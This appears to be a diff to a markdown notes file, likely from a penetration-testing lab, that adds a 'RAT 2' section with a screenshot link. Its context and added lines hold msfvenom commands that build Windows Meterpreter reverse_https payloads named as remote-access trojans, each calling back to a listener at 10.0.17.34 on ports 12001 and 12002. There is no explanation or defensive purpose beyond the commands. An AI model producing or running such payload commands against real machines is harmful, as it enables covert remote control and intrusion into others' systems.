@@ -15,3 +15,15 @@ shell
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12001 -f exe -o rat1.exe
 
 ```
+
+<h3> RAT 2</h3>
+<img width="1294" height="667" alt="image" src="https://github.com/user-attachments/assets/67b6f297-505f-4577-8978-ec236ae7a705" />
+
+
+```
+shell
+
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -f exe -o rat2.exe
+
+```
+
